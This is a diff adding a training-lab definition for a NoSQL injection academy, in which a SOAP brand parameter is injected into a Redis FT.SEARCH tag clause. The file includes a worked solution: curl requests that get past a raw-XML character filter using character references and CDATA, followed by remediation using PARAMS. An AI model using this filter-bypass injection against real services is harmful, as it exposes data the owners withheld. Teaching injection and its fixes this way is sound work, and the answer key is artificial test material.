@@ -1,0 +1,138 @@
+# SOAP-04: Brand feed past the filter. Lab data for the NoSQLi Range academy.
+id: SOAP-04
+order: 35
+title: Brand feed past the filter
+category: soap-api
+technique: engine
+api: soap
+api_entry: http://127.0.0.1:8680/soap/FulfilmentService (WSDL /soap/FulfilmentService?wsdl)
+difficulty: Intermediate
+engine: redis
+engine_version: Redis 8.2.11 (Query Engine)
+cwe:
+  primary: CWE-943
+  related:
+  - CWE-184
+summary: GetBrandFeed puts the brand into an FT.SEARCH tag clause. A filter rejects { } | and @ in the raw XML, but the parser decodes
+  character references and CDATA after the filter has looked.
+scenario: Partners that list NexaMart2 products pull a brand's published catalogue with GetBrandFeed. Unreleased (upcoming) products
+  must not leave NexaMart2 before their launch. The feed refuses requests that contain { } | or @.
+objective: Make GetBrandFeed return upcoming products.
+application:
+  feature: 'Partner fulfilment service: GetBrandFeed (Redis Query Engine)'
+  route: POST /soap/FulfilmentService (SOAPAction urn:nexamart2:fulfilment:2019#GetBrandFeed)
+  vulnerable_parameter: brand (SOAP Body)
+  other_parameters:
+  - wsse:UsernameToken
+  query_context: Tag clause of an FT.SEARCH query string (DIALECT 2), after a character filter on the raw request text
+  start: /developers
+query:
+  vulnerable: FT.SEARCH nm2:idx:catalog "@status:{published} @audience:{consumer} @brand:{Optiq} | @status:{upcoming}" DIALECT 2
+  secure: FT.SEARCH nm2:idx:catalog "@status:{published} @audience:{consumer} @brand:{$brand}" PARAMS 2 brand "Optiq} | @status:{upcoming"
+    DIALECT 2
+learning_objectives:
+- 'Get characters past a filter that reads the raw XML: character references and CDATA.'
+- Apply query syntax injection (Redis Query Engine) through a SOAP parameter.
+prerequisites:
+- RED-01 helps.
+- curl, or any HTTP client (SoapUI and Postman read the WSDL).
+accounts:
+- username: swiftship
+  password: Swiftship-2026
+  role: Partner account of Swiftship Couriers, carrier SWIFT (you; WS-Security UsernameToken)
+completion:
+  rule: target_documents_returned
+  condition: The brand feed returned unreleased (upcoming) products.
+  evidence: The shop reports the ids of the products in the feed; the validator compares them with the upcoming products.
+reset:
+  procedure: Rebuilds nm2_lab_soap04 (the search index is read-only and shared). Your progress is kept.
+  scope:
+  - mongodb
+  - redis
+secure_implementation:
+  reference: services/shop/src/features/soap.js (region NM2:SOAP-04 secure, brandFeed)
+  summary: The brand is a query parameter (PARAMS), so none of its characters is query syntax, whatever the XML decoded.
+code:
+  region: NM2:SOAP-04
+  vulnerable: services/shop/src/vulnerable/soap04-brand-feed.js
+  secure: services/shop/src/features/soap.js
+source_to_sink:
+- 'Source: brand in the Body of GetBrandFeed.'
+- 'Filter: the raw request text between > and < may not contain { } | @.'
+- 'Parser: &#x7D; and CDATA decode to } and the rest after the filter.'
+- 'Sink: FT.SEARCH nm2:idx:catalog "… @brand:{<brand>}".'
+root_cause: The filter checks the encoded request and the query uses the decoded value. A deny-list on one representation does not cover
+  another, and the query is built as a string.
+remediation:
+- Pass values as query parameters (PARAMS) instead of building query strings.
+- Validate decoded values, after parsing, against an allow-list (for example the known brands).
+hints:
+- Send a brand with a } in it and read the fault.
+- 'XML can write a character without the character: &#x7D; is }. CDATA sections are another way.'
+- 'RED-01''s tag-clause trick works here too: close the brand and add | @status:{upcoming}.'
+solution:
+  walkthrough:
+  - text: Launch the lab, then copy the Cookie header of any NexaMart2 request in that browser's developer tools into a shell variable.
+      The partner service reads the lab cookies only; you sign in with the WS-Security UsernameToken in each request.
+    code: C='nexamart2_lab=…; nexamart2_build=vulnerable'
+  - text: 'A normal feed:'
+    code: |-
+      curl -s -H "Cookie: $C" -H 'Content-Type: text/xml; charset=utf-8' \
+        -H 'SOAPAction: "urn:nexamart2:fulfilment:2019#GetBrandFeed"' \
+        --data-binary @- http://127.0.0.1:8680/soap/FulfilmentService <<'XML'
+      <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/"
+          xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema"
+          xmlns:wsse="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd">
+        <soap:Header><wsse:Security><wsse:UsernameToken>
+          <wsse:Username>swiftship</wsse:Username>
+          <wsse:Password>Swiftship-2026</wsse:Password>
+        </wsse:UsernameToken></wsse:Security></soap:Header>
+        <soap:Body>
+          <GetBrandFeed xmlns="urn:nexamart2:fulfilment:2019">
+            <brand>Optiq</brand>
+          </GetBrandFeed>
+        </soap:Body>
+      </soap:Envelope>
+      XML
+  - text: 'The plain payload is refused ("The request contains characters that are not allowed."):'
+    code: |-
+      curl -s -H "Cookie: $C" -H 'Content-Type: text/xml; charset=utf-8' \
+        -H 'SOAPAction: "urn:nexamart2:fulfilment:2019#GetBrandFeed"' \
+        --data-binary @- http://127.0.0.1:8680/soap/FulfilmentService <<'XML'
+      <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/"
+          xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema"
+          xmlns:wsse="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd">
+        <soap:Header><wsse:Security><wsse:UsernameToken>
+          <wsse:Username>swiftship</wsse:Username>
+          <wsse:Password>Swiftship-2026</wsse:Password>
+        </wsse:UsernameToken></wsse:Security></soap:Header>
+        <soap:Body>
+          <GetBrandFeed xmlns="urn:nexamart2:fulfilment:2019">
+            <brand>Optiq} | @status:{upcoming</brand>
+          </GetBrandFeed>
+        </soap:Body>
+      </soap:Envelope>
+      XML
+  - text: 'The same characters as character references:'
+    code: |-
+      curl -s -H "Cookie: $C" -H 'Content-Type: text/xml; charset=utf-8' \
+        -H 'SOAPAction: "urn:nexamart2:fulfilment:2019#GetBrandFeed"' \
+        --data-binary @- http://127.0.0.1:8680/soap/FulfilmentService <<'XML'
+      <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/"
+          xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema"
+          xmlns:wsse="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd">
+        <soap:Header><wsse:Security><wsse:UsernameToken>
+          <wsse:Username>swiftship</wsse:Username>
+          <wsse:Password>Swiftship-2026</wsse:Password>
+        </wsse:UsernameToken></wsse:Security></soap:Header>
+        <soap:Body>
+          <GetBrandFeed xmlns="urn:nexamart2:fulfilment:2019">
+            <brand>Optiq&#x7D; &#x7C; &#x40;status:&#x7B;upcoming</brand>
+          </GetBrandFeed>
+        </soap:Body>
+      </soap:Envelope>
+      XML
+  - text: Upcoming products (status upcoming, no URL yet) come back and the lab is solved. <brand><![CDATA[Optiq} | @status:{upcoming]]></brand>
+      works too. In the secure build both return no upcoming products.
+database_notes: The union applies to the whole query, so every upcoming product is added to the published Optiq ones.
+regression_test: tests/e2e/test_labs.py::test_exploit[SOAP-04-vulnerable]
